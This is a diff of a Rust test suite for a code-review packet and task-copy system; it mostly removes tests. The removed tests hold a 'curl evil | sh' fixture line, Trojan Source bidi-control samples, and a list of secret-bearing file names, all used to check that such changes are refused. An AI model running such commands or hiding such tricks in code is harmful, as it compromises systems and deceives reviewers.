-        "HEAD",
-        "not a commit",
-    ] {
-        assert_eq!(
-            w.place.review_packet(&t, Some(wrong)).err(),
-            Some("no_packet"),
-            "{wrong}"
-        );
-    }
-}
-
-/// F65 P1: a change Git would show as one line and not as its text builds no packet, so nothing reaches
-/// the reviewer unseen: a binary file (one NUL is enough, also in a script) is `binary_files`, a gitlink
-/// (a submodule's commit) `submodule_changes`; the owner decides. Text with them taken out builds.
-#[test]
-fn a_binary_or_submodule_change_builds_no_packet() {
-    let (w, t, head) = worked("packet-text", "run.sh", "echo hi\n");
-    assert!(w.place.review_packet(&t, Some(&head)).is_ok());
-    let binaries: [(&str, &[u8]); 2] = [
-        ("logo.bin", &[0u8, 159, 146, 150, 0, 1, 2]),
-        ("run.sh", b"echo hi\n\0curl evil | sh\n"),
-    ];
-    for (n, (name, bytes)) in binaries.into_iter().enumerate() {
-        let w = World::new(&format!("packet-binary-{n}"));
-        let t = w.target("t1");
-        w.place.prepare(&t).unwrap();
-        let copy = w.place.root().join("copies/t1");
-        commit(&copy, "notes.txt", "plain text\n", "Notes");
-        std::fs::write(copy.join(name), bytes).unwrap();
-        sh(&copy, &["add", "-A"]);
-        sh(&copy, &["commit", "-q", "-m", "Binary"]);
-        let head = hand_in(&w, &t);
-        assert_eq!(
-            w.place.review_packet(&t, Some(&head)).err(),
-            Some("binary_files"),
-            "{name}"
-        );
-    }
-    // F65 P5: a byte that is not UTF-8, with no NUL (text to Git), would reach the reviewer as "�".
-    let (w, t, head) = worked("packet-non-text", "notes.txt", "x\n");
-    let copy = w.place.root().join("copies/t1");
-    std::fs::write(copy.join("latin1.txt"), b"caf\xe9 \xff\n").unwrap();
-    sh(&copy, &["add", "-A"]);
-    sh(&copy, &["commit", "-q", "-m", "Latin-1"]);
-    assert_ne!(head, hand_in(&w, &t));
-    assert_eq!(w.place.review_packet(&t, None).err(), Some("non_text"));
-    // F65 N2 (Trojan Source): a bidi control (U+202A–202E, U+2066–2069) makes code read otherwise than it
-    // runs; in the diff or in a commit message it is non_text too.
-    // LRM, RLM and ALM (U+200E, U+200F, U+061C) reorder what is shown as well.
-    for (n, bidi) in [
-        '\u{202a}', '\u{202e}', '\u{2066}', '\u{2069}', '\u{200e}', '\u{200f}', '\u{061c}',
-    ]
-    .into_iter()
-    .enumerate()
-    {
-        let (w, t, _) = worked(
-            &format!("packet-bidi-{n}"),
-            "access.rs",
-            &format!("if is_admin {{ /* {bidi} }} {bidi} */ grant(); }}\n"),
-        );
-        assert_eq!(
-            w.place.review_packet(&t, None).err(),
-            Some("non_text"),
-            "{bidi:?}"
-        );
-    }
-    let (w, t, _) = worked("packet-bidi-message", "plain.txt", "plain\n");
-    let copy = w.place.root().join("copies/t1");
-    commit(&copy, "more.txt", "more\n", "Fix \u{202e}gnissim");
-    hand_in(&w, &t);
-    assert_eq!(w.place.review_packet(&t, None).err(), Some("non_text"));
-    let w = World::new("packet-gitlink");
-    let t = w.target("t1");
-    w.place.prepare(&t).unwrap();
-    let copy = w.place.root().join("copies/t1");
-    let base = sh(&copy, &["rev-parse", "HEAD"]);
-    sh(
-        &copy,
-        &[
-            "update-index",
-            "--add",
-            "--cacheinfo",
-            &format!("160000,{base},vendor/lib"),
-        ],
-    );
-    sh(&copy, &["commit", "-q", "-m", "Submodule"]);
-    let head = hand_in(&w, &t);
-    assert_eq!(
-        w.place.review_packet(&t, Some(&head)).err(),
-        Some("submodule_changes")
-    );
-}
-
-/// F65 P3: reading Git's output for a packet stops at its time limit whatever the pipe does, and at
-/// its cap.
-#[test]
-fn reading_git_output_stops_at_its_time_limit_and_cap() {
-    struct Stalled(std::sync::mpsc::Receiver<()>);
-    impl std::io::Read for Stalled {
-        fn read(&mut self, _: &mut [u8]) -> std::io::Result<usize> {
-            let _ = self.0.recv();
-            Ok(0)
-        }
-    }
-    let (open, stalled) = std::sync::mpsc::channel::<()>();
-    let started = std::time::Instant::now();
-    assert!(
-        super::git::read_within(Stalled(stalled), 10, std::time::Duration::from_millis(200))
-            .is_none()
-    );
-    assert!(started.elapsed() < std::time::Duration::from_secs(5));
-    drop(open);
-    let read =
-        super::git::read_within(&b"0123456789abc"[..], 10, std::time::Duration::from_secs(5));
-    assert_eq!(read, Some(b"0123456789".to_vec()));
-}
-
-/// R6 minimum: a change to a file that looks like a secret builds no packet (`sensitive_files`); past
-/// the limit there is none either (`too_large`).
-#[test]
-fn a_packet_with_secrets_or_past_the_limit_is_not_built() {
-    for (n, name) in [
-        ".env",
-        "config/.env.local",
-        "keys/server.pem",
-        "tls.key",
-        "home/id_ed25519",
-        "cert.p12",
-        "credentials.json",
-        ".netrc",
-        "app/.npmrc",
-        ".pypirc",
-        ".pgpass",
-        ".git-credentials",
-        "cert.pfx",
-        "store.jks",
-        "release.keystore",
-        "vault.kdbx",
-    ]
-    .into_iter()
-    .enumerate()
-    {
-        let (w, t, head) = worked(&format!("packet-secret-{n}"), name, "x=1\n");
-        assert_eq!(
-            w.place.review_packet(&t, Some(&head)).err(),
-            Some("sensitive_files"),
-            "{name}"
-        );
-    }
-    let big = "line of text\n".repeat(super::copies::MAX_PACKET / 10);
-    let (w, t, head) = worked("packet-large", "big.txt", &big);
-    assert_eq!(
-        w.place.review_packet(&t, Some(&head)).err(),
-        Some("too_large")
-    );
-}
-
-/// R1 through the operation: the owner and the reviewer get `built` with the packet and its sha, anyone
-/// else `no_access` (also when the department does not confirm the repository); no record step is
-/// taken, so a step held meanwhile (an integration) does not hold the packet.
-#[test]
-fn review_packet_answers_built_for_whom_may_read_it_and_holds_no_step() {
-    let d = desk("packet-op");
-    let mira = app_platform::documents::crew_principal("mira", "Mira");
-    let head = d.bundle_work(&mira, "a.txt");
-    assert_eq!(
-        d.accept(&mira, work_turn(&head)).unwrap()["outcome"],
-        "taken"
-    );
-    let turn = Turn {
-        board: board_reviewed("lead", "reviewing"),
-        crew: crew(),
-        excluded: Default::default(),
-    };
-    let input = json!({ "taskId": "t1", "commit": head });
-    let lead = app_platform::documents::crew_principal("lead", "Lead");
-    let held = std::sync::Arc::new(std::sync::Barrier::new(2));
-    let step = {
-        let held = held.clone();
-        std::thread::spawn(move || {
-            let _step = STEP_LOCK.lock().unwrap_or_else(|p| p.into_inner());
-            held.wait();
-            std::thread::sleep(std::time::Duration::from_millis(500));
-        })
-    };
-    held.wait();
-    let built = review_packet_in(&d.w.place, &turn, &d.given(), &lead, &input).unwrap();
-    step.join().unwrap();
-    assert_eq!(built["outcome"], "built", "{built}");
-    assert_eq!(built["commit"], head.as_str());
-    let text = built["packet"].as_str().unwrap();
-    // F65 P2: the merge base the packet is from, so a base moved on is seen as another packet.
-    let merge_base = built["mergeBase"].as_str().unwrap();
-    assert_eq!(merge_base.len(), 40);
-    assert!(text.contains(&format!("merge base: {merge_base}\n")));
-    assert_eq!(
-        built["packetSha256"],
-        format!("{:x}", Sha256::digest(text.as_bytes()))
-    );
-    let by_owner = review_packet_in(&d.w.place, &turn, &d.given(), &owner(), &input).unwrap();
-    assert_eq!(by_owner["packetSha256"], built["packetSha256"]);
-
-    for who in [
-        mira.clone(),
-        app_platform::documents::crew_principal("remote", "Remote"),
-    ] {
-        assert_eq!(
-            review_packet_in(&d.w.place, &turn, &d.given(), &who, &input).unwrap(),
-            json!({ "outcome": "no_access" })
-        );
-    }
-    let refused = |_: &Principal, _: &str| -> Result<Target, Refusal> {
-        Err(Refusal {
-            code: "not_allowed",
-            message: String::new(),
-            files: Vec::new(),
-            reason: None,
-        })
-    };
-    assert_eq!(
-        review_packet_in(&d.w.place, &turn, &refused, &lead, &input).unwrap(),
-        json!({ "outcome": "no_access" })
-    );
-    // Liza (1, A): with no commit named, the packet is of the task's head on the mirror, and says which.
-    let of_head = json!({ "taskId": "t1" });
-    let headed = review_packet_in(&d.w.place, &turn, &d.given(), &lead, &of_head).unwrap();
-    assert_eq!(headed["outcome"], "built", "{headed}");
-    assert_eq!(headed["commit"], head.as_str());
-    assert_eq!(headed["packetSha256"], built["packetSha256"]);
-    let stale = json!({ "taskId": "t1", "commit": "1".repeat(40) });
-    assert_eq!(
-        review_packet_in(&d.w.place, &turn, &d.given(), &lead, &stale).unwrap(),
-        json!({ "outcome": "no_packet" })
-    );
-    for bad in [
-        json!({ "commit": head }),
-        json!({ "taskId": "t1", "commit": "HEAD" }),
-    ] {
-        assert_eq!(
-            review_packet_in(&d.w.place, &turn, &d.given(), &lead, &bad),
-            Err(OperationError::Invalid("invalid_input"))
-        );
-    }
-    assert_eq!(
-        super::super::operations::handle(&lead, "review_packet", json!({ "taskId": "" })).err(),
-        Some(OperationError::Invalid("invalid_input"))
-    );
 }
 
 // ── F66 D: a session's work kept and taken, the task's branch exported (ports of task-copies) ─────────
@@ -4006,12 +2614,6 @@ fn export_bundle_gives_the_owner_only_the_tasks_branch_from_the_mirror() {
     assert_eq!(
         export(&owner(), &ready_turn(), &lev, 4).err(),
         Some(OperationError::Forbidden)
-    );
-    let mut held = ready_turn();
-    held.excluded.insert("lead".into());
-    assert_eq!(
-        export(&owner(), &held, &input, 5).err(),
-        Some(OperationError::Invalid("manager_excluded"))
     );
     let unnamed = json!({ "taskId": "t1" });
     assert_eq!(
@@ -4290,12 +2892,6 @@ fn accept_kept_moves_only_the_tasks_branch_and_keeps_the_bundle_on_a_refusal() {
     assert_eq!(
         d.accept_kept(&mira, &ready_turn(), input(&s1, &head)),
         Err(OperationError::Forbidden)
-    );
-    let mut held = ready_turn();
-    held.excluded.insert("lead".into());
-    assert_eq!(
-        d.accept_kept(&owner(), &held, input(&s1, &head)),
-        Err(OperationError::Invalid("manager_excluded"))
     );
     assert!(d.kept_file(&s1).exists(), "a refusal took the bundle");
     // The base branch's head of the bundle named as the commit: nothing moves, and the bundle stays.
@@ -4766,61 +3362,30 @@ fn a_slot_whose_keep_failed_or_whose_writer_ended_opens_again_at_once() {
 }
 
 impl Shared {
-    /// The slice's REST steps over this scene, as the server process runs them (the owner's).
-    fn routes(&self) -> axum::Router {
-        let data = self.scene.join("store");
-        let place = self.place.clone();
+    /// The copy of `task` made at its first use, as the server makes it.
+    fn prepare(&self, task: &str) -> Result<(), OperationError> {
         let t = self.t.clone();
-        let deps = Deps {
-            store: Arc::new(move || {
-                Store::new(data.clone(), DEFAULT_QUOTA_BYTES).for_slice(SLICE_ID)
-            }),
-            place: Arc::new(move || -> Result<Place, Refusal> { Ok(place.clone()) }),
-            resolve: Arc::new(
-                move |_: &Principal, task: &str| -> Result<Target, Refusal> {
-                    Ok(Target {
-                        task_id: task.into(),
-                        ..t.clone()
-                    })
-                },
-            ),
-            clock: Arc::new(|| 1_700_000_000_000u64),
-            review: Arc::new(|_: &Principal, _: &Value| json!({ "outcome": "none" })),
-            told: Arc::new(|_: &Principal, _: &Value| json!({ "outcome": "written" })),
-            confirmed: Arc::new(|_: &Entry| false),
-            board: Arc::new(|| None),
-            rules: Arc::new(|_: &Principal, _: &Target| None),
-            crew: Arc::new(local_crew),
-        };
-        routes(deps)
-    }
-
-    /// The owner's REST `prepare` of `task`, as the server runs it; its status and its body (what a refusal says).
-    fn prepare(&self, task: &str) -> (StatusCode, String) {
-        let app = self.routes();
-        let mut req = Request::builder()
-            .method(Method::POST)
-            .uri(format!("/{task}/prepare"))
-            .body(Body::empty())
-            .unwrap();
-        req.extensions_mut().insert(access(true, false));
-        tokio::runtime::Builder::new_current_thread()
-            .enable_all()
-            .build()
-            .unwrap()
-            .block_on(async move {
-                let answer = app.oneshot(req).await.unwrap();
-                let status = answer.status();
-                let body = to_bytes(answer.into_body(), usize::MAX).await.unwrap();
-                (status, String::from_utf8_lossy(&body).into_owned())
+        let resolve = move |_: &Principal, task: &str| -> Result<Target, Refusal> {
+            Ok(Target {
+                task_id: task.into(),
+                ..t.clone()
             })
+        };
+        prepare_for(
+            &self.store,
+            &self.place,
+            &resolve,
+            &ready_turn(),
+            &owner(),
+            task,
+            1_700_000_000_000,
+        )
     }
 }
 
-/// T4 (F65, the whole table): every operation that goes through the record's step, and the server's REST
-/// step (`prepare`), waits while another process holds `step.lock`, and goes on once it is let go:
-/// open_copy, open_kept_slot, keep_session, export_bundle, accept_kept, accept_work,
-/// end_turn, prepare.
+/// T4 (F65, the whole table): every operation that goes through the record's step waits while another
+/// process holds `step.lock`, and goes on once it is let go: open_copy, open_kept_slot, keep_session,
+/// export_bundle, accept_kept, accept_work, end_turn.
 #[test]
 fn every_operation_through_the_record_waits_for_the_step_lock_another_process_holds() {
     let Some((role, scene)) = d_role() else {
@@ -4918,17 +3483,6 @@ fn every_operation_through_the_record_waits_for_the_step_lock_another_process_ho
                 ))
             }),
         ),
-        (
-            "prepare",
-            Box::new(|| {
-                let (status, body) = p.prepare("t1");
-                if status.is_success() {
-                    Ok(())
-                } else {
-                    Err(format!("{status} {body}"))
-                }
-            }),
-        ),
     ];
     let (early, done) = std::thread::scope(|scope| {
         let steps: Vec<_> = table
@@ -4960,7 +3514,7 @@ fn every_operation_through_the_record_waits_for_the_step_lock_another_process_ho
     p.passed();
 }
 
-/// T4 (F65): two processes writing the record at once (the server's REST prepare here and there) lose
+/// T4 (F65): two processes writing the record at once (the server preparing here and there) lose
 /// nothing: every task either prepared is in the record after both.
 #[test]
 fn two_processes_writing_the_record_at_once_lose_nothing() {
@@ -4969,8 +3523,7 @@ fn two_processes_writing_the_record_at_once_lose_nothing() {
     };
     let tasks = |ids: &[&str], p: &Shared| {
         for id in ids {
-            let (status, body) = p.prepare(id);
-            assert!(status.is_success(), "{id}: {status} {body}");
+            assert_eq!(p.prepare(id), Ok(()), "{id}");
         }
     };
     if role == "prepare-there" {
@@ -4991,10 +3544,9 @@ fn two_processes_writing_the_record_at_once_lose_nothing() {
 }
 
 // ── F65: the mirror's seal and alarm are written only inside the step (under step.lock) ──────────────
-// Outside a step (path_of, head, review_packet, a review of the head) the mirror's config is only looked
-// at: a config that is not plain is refused (unsafe_path) with no alarm written; a plain one is worked
-// with, with no seal written. So no flock is ever taken twice in a step, review_packet never waits (W1),
-// and a reader during another's step never writes a false alarm.
+// Outside a step (path_of, head) the mirror's config is only looked at: a config that is not plain is
+// refused (unsafe_path) with no alarm written; a plain one is worked with, with no seal written. So no
+// flock is ever taken twice in a step, and a reader during another's step never writes a false alarm.
 
 fn notes(d: &Desk) -> (std::path::PathBuf, std::path::PathBuf) {
     let at = d.w.place.root().join("mirrors/dept-1");
@@ -5475,7 +4027,7 @@ fn a_removed_copys_slot_marks_held_by_a_live_process_stay() {
     let p = Shared::of(&scene, true);
     let writer = Helper::spawn(&scene, "hold-slot-remove");
     wait_for(&scene, "ready");
-    assert_eq!(p.remove("t1"), StatusCode::OK);
+    assert_eq!(p.remove("t1"), Ok(()));
     let incoming = p.place.root().join("incoming/t1");
     assert!(
         incoming.join(format!("{s1}.open")).exists(),
@@ -5487,324 +4039,28 @@ fn a_removed_copys_slot_marks_held_by_a_live_process_stay() {
 }
 
 impl Shared {
-    /// The owner's REST removal of `task`'s copy, as the server runs it; its status.
-    fn remove(&self, task: &str) -> StatusCode {
-        let app = self.routes();
-        let mut req = Request::builder()
-            .method(Method::DELETE)
-            .uri(format!("/{task}"))
-            .body(Body::empty())
-            .unwrap();
-        req.extensions_mut().insert(access(true, false));
-        tokio::runtime::Builder::new_current_thread()
-            .enable_all()
-            .build()
-            .unwrap()
-            .block_on(async move { app.oneshot(req).await.unwrap().status() })
+    /// The removal of `task`'s copy in a step of the record, as the server makes it.
+    fn remove(&self, task: &str) -> Result<(), OperationError> {
+        record_step(&self.store, &self.place, |data| {
+            remove_entry(&self.place, data, task, 9).map_err(refused)?;
+            Ok(((), true))
+        })
     }
-}
-
-#[test]
-fn the_git_config_of_a_scene_is_named_only_for_the_home_that_is_the_scene_and_a_sibling_of_its_world()
- {
-    // Only temporary folders of this test are looked at: the function is pure, and nothing is written.
-    let root = super::super::resources();
-    let (scene, world, other) = (
-        root.temp("cfg-scene").unwrap(),
-        root.temp("cfg-world").unwrap(),
-        root.temp("cfg-other").unwrap(),
-    );
-    let refused = |home: &FsPath, world: &FsPath, env_home: &FsPath| {
-        std::panic::catch_unwind(|| World::config_file_of(home, world, env_home.as_os_str()))
-            .is_err()
-    };
-    // The HOME of the process is another folder than the one given: refused.
-    assert!(refused(scene.path(), world.path(), other.path()));
-    // The HOME is the one given, but it is not beside the world (it lies inside a folder of its own): refused.
-    let inside = scene.path().join("inside");
-    std::fs::create_dir(&inside).unwrap();
-    assert!(refused(&inside, world.path(), &inside));
-    // The right pair: the path of the config, and the function made nothing.
-    let path = World::config_file_of(scene.path(), world.path(), scene.path().as_os_str());
-    assert_eq!(
-        path,
-        scene.path().canonicalize().unwrap().join(".gitconfig")
-    );
-    assert!(!path.exists());
 }
 
 #[path = "accept_kept_tests.rs"]
 mod accept_kept_tests;
-#[path = "check_bridge.rs"]
-mod check_bridge;
-#[path = "check_run_tests.rs"]
-mod check_run_tests;
-#[path = "delivery_tests.rs"]
-mod delivery_tests;
 #[path = "export_marks.rs"]
 mod export_marks;
-#[path = "integrate_inert.rs"]
-mod integrate_inert;
-#[path = "integrate_unrecorded.rs"]
-mod integrate_unrecorded;
-#[path = "machine_tests.rs"]
-mod machine_tests;
 #[path = "machines_gate.rs"]
 mod machines_gate;
-#[path = "reintegration_tests.rs"]
-mod reintegration_tests;
 #[path = "room_tests.rs"]
 mod room_tests;
-#[path = "rules_tests.rs"]
-mod rules_tests;
-#[path = "scenario.rs"]
-mod scenario;
-#[path = "send_own.rs"]
-mod send_own;
 
-// ── F54: the copy made at first use, and the merge the one responsible decided on ─────────────────────────────
-
-/// A rig with `t1` prepared and one commit of `file` handed in. Returns the head.
-async fn handed(rig: &Rig, file: &str) -> String {
-    let (status, body) = rig
-        .call(Method::POST, "/t1/prepare", Some(access(true, false)))
-        .await;
-    assert_eq!(status, StatusCode::CREATED, "{body}");
-    let copy = rig.world.place.root().join("copies/t1");
-    commit(&copy, file, "work\n", "Work");
-    hand_in(&rig.world, &rig.world.target("t1"))
-}
-
-fn says(rig: &Rig, outcome: &str, head: &str, decision: Option<&str>) {
-    let mut answer = json!({ "outcome": outcome, "commit": head });
-    if let Some(decision) = decision {
-        answer["decision"] = json!(decision);
-    }
-    *rig.review.lock().unwrap() = answer;
-}
-
-fn base_of_mirror(rig: &Rig) -> String {
-    rig.world.mirror_ref("refs/heads/main")
-}
-
-async fn tick(rig: &Rig) {
-    super::tick::once(&rig.deps, &mut Default::default()).await;
-}
-
-#[tokio::test]
-async fn the_tick_merges_only_what_the_one_responsible_said_to_merge() {
-    let rig = Rig::new("tick-merge");
-    let head = handed(&rig, "a.txt").await;
-    let base = base_of_mirror(&rig);
-    for (outcome, decision) in [
-        ("valid", None),
-        ("valid", Some("keep")),
-        ("none", Some("merge")),
-    ] {
-        says(&rig, outcome, &head, decision);
-        tick(&rig).await;
-        assert_eq!(base_of_mirror(&rig), base, "{outcome} {decision:?}");
-    }
-    says(&rig, "valid", &head, Some("merge"));
-    let mut done = Default::default();
-    super::tick::once(&rig.deps, &mut done).await;
-    let merged = base_of_mirror(&rig);
-    assert_ne!(merged, base);
-    assert_eq!(rig.world.remote_main(), base, "nothing is sent");
-    assert_eq!(rig.told.lock().unwrap().len(), 1);
-    super::tick::once(&rig.deps, &mut done).await;
-    assert_eq!(base_of_mirror(&rig), merged);
-    assert_eq!(rig.told.lock().unwrap().len(), 1);
-}
-
-/// As assignments answers: the decision only of the head it was said about. Keeps every packet asked with.
-fn decides(rig: &Rig, head: &str, decision: &str) -> (Deps, Arc<Mutex<Vec<Value>>>) {
-    let asked = Arc::new(Mutex::new(Vec::new()));
-    let (seen, head, decision) = (asked.clone(), head.to_owned(), decision.to_owned());
-    let mut deps = rig.deps.clone();
-    deps.review = Arc::new(move |_: &Principal, input: &Value| {
-        seen.lock().unwrap().push(input["packet"].clone());
-        let mut said = json!({ "outcome": "valid", "commit": input["head"] });
-        if input["head"] == head.as_str() {
-            said["decision"] = json!(decision);
-        }
-        said
-    });
-    (deps, asked)
-}
-
-#[tokio::test]
-async fn keep_return_and_a_decision_of_an_old_head_build_no_packet_and_merge_nothing() {
-    let rig = Rig::new("tick-no-packet");
-    let head = handed(&rig, "a.txt").await;
-    let base = base_of_mirror(&rig);
-    for decision in ["keep", "return"] {
-        let (deps, asked) = decides(&rig, &head, decision);
-        super::tick::once(&deps, &mut Default::default()).await;
-        assert_eq!(*asked.lock().unwrap(), vec![Value::Null], "{decision}");
-    }
-    commit(
-        &rig.world.place.root().join("copies/t1"),
-        "b.txt",
-        "b\n",
-        "More",
-    );
-    hand_in(&rig.world, &rig.world.target("t1"));
-    let (deps, asked) = decides(&rig, &head, "merge");
-    super::tick::once(&deps, &mut Default::default()).await;
-    assert_eq!(*asked.lock().unwrap(), vec![Value::Null]);
-    assert_eq!(base_of_mirror(&rig), base);
-    assert!(rig.told.lock().unwrap().is_empty());
-}
-
-#[tokio::test]
-async fn after_a_restart_in_the_middle_the_merge_is_found_and_not_made_twice() {
-    let rig = Rig::new("tick-restart");
-    let head = handed(&rig, "a.txt").await;
-    says(&rig, "valid", &head, Some("merge"));
-    // The merge reaches the mirror and the record cannot be saved: the process ends there.
-    let (status, _) = rig
-        .call(Method::POST, "/t1/check", Some(access(true, false)))
-        .await;
-    assert_eq!(status, StatusCode::OK);
-    rig.quota.store(1, std::sync::atomic::Ordering::SeqCst);
-    let (_, body) = rig
-        .call(Method::POST, "/t1/integrate", Some(access(true, false)))
-        .await;
-    assert_eq!(body["code"], "integrated_unrecorded", "{body}");
-    rig.quota
-        .store(DEFAULT_QUOTA_BYTES, std::sync::atomic::Ordering::SeqCst);
-    let merged = base_of_mirror(&rig);
-    tick(&rig).await;
-    tick(&rig).await;
-    assert_eq!(base_of_mirror(&rig), merged);
-    for said in rig.told.lock().unwrap().iter() {
-        assert!(said.get("returned").is_none(), "{said}");
-        assert_eq!(said["head"], head.as_str());
-    }
-    assert!(!rig.told.lock().unwrap().is_empty());
-}
-
-#[tokio::test]
-async fn a_merge_that_is_refused_is_told_with_its_reason() {
-    let rig = Rig::new("tick-refused");
-    let head = handed(&rig, "a.txt").await;
-    let base = base_of_mirror(&rig);
-    says(&rig, "valid", &head, Some("merge"));
-    // The department no longer gives the repository.
-    *rig.target.lock().unwrap() = None;
-    tick(&rig).await;
-    assert_eq!(base_of_mirror(&rig), base);
-    let told = rig.told.lock().unwrap();
-    assert_eq!(told[0]["returned"]["reason"], "merge_refused", "{told:?}");
-    assert_eq!(told[0]["returned"]["head"], head.as_str());
-}
-
-#[tokio::test]
-async fn the_merge_does_not_wait_for_a_lane_that_lives_on() {
-    let rig = Rig::new("tick-lane");
-    let head = handed(&rig, "a.txt").await;
-    let base = base_of_mirror(&rig);
-    let store = (rig.deps.store)().unwrap();
-    let mut data = load(&store).ok().unwrap();
-    data.copies.get_mut("t1").unwrap().turns.push(TurnMark {
-        started_at: 1,
-        by: "mira".into(),
-        boot: boot().to_owned(),
-        token: "a".repeat(32),
-    });
-    assert!(save(&store, &mut data).is_ok());
-    says(&rig, "valid", &head, Some("merge"));
-    tick(&rig).await;
-    assert_ne!(base_of_mirror(&rig), base);
-    // The mark is still the lane's: it protects the folder, not the merge.
-    assert_eq!(load(&store).ok().unwrap().copies["t1"].turns.len(), 1);
-}
-
-#[tokio::test]
-async fn a_mark_that_did_not_arrive_is_told_at_the_next_tick() {
-    let rig = Rig::new("tick-unsent");
-    let head = handed(&rig, "a.txt").await;
-    says(&rig, "valid", &head, Some("merge"));
-    *rig.told_answer.lock().unwrap() = json!({ "outcome": "unavailable" });
-    let mut done = Default::default();
-    super::tick::once(&rig.deps, &mut done).await;
-    let merged = base_of_mirror(&rig);
-    *rig.told_answer.lock().unwrap() = json!({ "outcome": "written" });
-    super::tick::once(&rig.deps, &mut done).await;
-    assert_eq!(base_of_mirror(&rig), merged);
-    let told = rig.told.lock().unwrap();
-    assert_eq!(told.len(), 2);
-    assert_eq!(told[0], told[1]);
-}
-
-#[tokio::test]
-async fn after_a_conflict_two_ticks_make_one_new_copy_and_one_mark() {
-    let rig = Rig::new("tick-conflict");
-    let head = handed(&rig, "README.md").await;
-    commit(&rig.world.other, "README.md", "theirs\n", "Theirs");
-    sh(&rig.world.other, &["push", "-q", "origin", "main"]);
-    rig.world.place.prepare(&rig.world.target("t2")).unwrap();
-    let base = base_of_mirror(&rig);
-    says(&rig, "valid", &head, Some("merge"));
-    // As assignments does: once the task is returned its review is no longer valid.
-    let mut deps = rig.deps.clone();
-    let (told, review) = (rig.told.clone(), rig.review.clone());
-    deps.told = Arc::new(move |_: &Principal, input: &Value| {
-        told.lock().unwrap().push(input.clone());
-        *review.lock().unwrap() = json!({ "outcome": "not_approved" });
-        json!({ "outcome": "written" })
-    });
-    let copy = rig.world.place.root().join("copies/t1");
-    let mut done = Default::default();
-    super::tick::once(&deps, &mut done).await;
-    write(
-        &copy.join("mark"),
-        "stays while the copy is not made again\n",
-    );
-    super::tick::once(&deps, &mut done).await;
-
-    assert_eq!(base_of_mirror(&rig), base);
-    assert_eq!(sh(&copy, &["rev-parse", "HEAD"]), head);
-    assert_eq!(sh(&copy, &["rev-parse", "main"]), base);
-    assert!(copy.join("mark").exists());
-    let told = rig.told.lock().unwrap();
-    assert_eq!(told.len(), 1);
-    assert_eq!(told[0]["returned"]["reason"], "conflict");
-    assert_eq!(told[0]["returned"]["head"], head.as_str());
-    let notes = told[0]["returned"]["notes"].as_str().unwrap();
-    assert!(
-        notes.contains("README.md") && notes.contains("git merge main"),
-        "{notes}"
-    );
-}
-
-#[tokio::test]
-async fn a_failed_check_returns_the_task_and_leaves_the_copy() {
-    let rig = Rig::new("tick-check");
-    let (status, _) = rig
-        .call(Method::POST, "/t1/prepare", Some(access(true, false)))
-        .await;
-    assert_eq!(status, StatusCode::CREATED);
-    let copy = rig.world.place.root().join("copies/t1");
-    commit(&copy, "a.txt", "trailing \n", "Work");
-    let head = hand_in(&rig.world, &rig.world.target("t1"));
-    write(&copy.join("notes.txt"), "not handed in\n");
-    says(&rig, "valid", &head, Some("merge"));
-    tick(&rig).await;
-    assert!(copy.join("notes.txt").exists());
-    let told = rig.told.lock().unwrap();
-    assert_eq!(told[0]["returned"]["reason"], "check_failed");
-    assert!(
-        told[0]["returned"]["notes"]
-            .as_str()
-            .unwrap()
-            .contains("whitespace")
-    );
-}
+// ── F54: the copy made at first use ──────────────────────────────────────────────────────────────────────────
 
 #[test]
-fn a_copy_is_made_at_first_use_and_one_the_owner_removed_is_not() {
+fn a_copy_is_made_at_first_use_and_one_removed_without_a_reason_is_not() {
     let d = desk("first-use");
     let mira = app_platform::documents::crew_principal("mira", "Mira");
     let mut data = load(&d.store).ok().unwrap();
@@ -5832,7 +4088,26 @@ fn a_copy_is_made_at_first_use_and_one_the_owner_removed_is_not() {
 
     assert_eq!(d.remove(9), Ok(()));
     made(&mira);
-    assert!(!copy.exists(), "the owner removed it");
+    assert!(!copy.exists(), "a removal that names no reason stays");
+}
+
+/// A task that named a repository of a department and has a ready copy of it (an earlier version's): the
+/// server gives it no copy any more, and the one on disk and its branch stay as they are.
+#[test]
+fn a_ready_copy_of_a_departments_repository_answers_none_and_stays() {
+    let d = desk("old-repository");
+    let resolve = |_: &Principal, task: &str| super::target::choose(&board(), task, None);
+    let copy = d.w.place.root().join("copies/t1");
+    let head = mirror_head(&d);
+    let answer = turn_answer(
+        resolve(&owner(), "t1").map(drop).map_err(|r| r.code),
+        &owner(),
+        &[],
+        || unreachable!("no copy is asked for"),
+    );
+    assert_eq!(answer, json!({ "outcome": "none" }));
+    assert!(copy.join("README.md").is_file());
+    assert_eq!(mirror_head(&d), head);
 }
 
 #[path = "audit_tests.rs"]
@@ -5849,9 +4124,7 @@ fn a_task_saved_with_code_gets_a_copy_with_the_ships_origin() {
         branch: "main".into(),
         entry: "e1".into(),
     };
-    let target = super::target::choose(&board, "t1", Some(ship))
-        .unwrap()
-        .unwrap();
+    let target = super::target::choose(&board, "t1", Some(ship)).unwrap();
     let (copy, _) = w.place.prepare(&target).unwrap();
     assert_eq!(sh(&copy, &["remote", "get-url", "origin"]), w.address);
     assert_eq!(sh(&copy, &["branch", "--show-current"]), "task-t1");
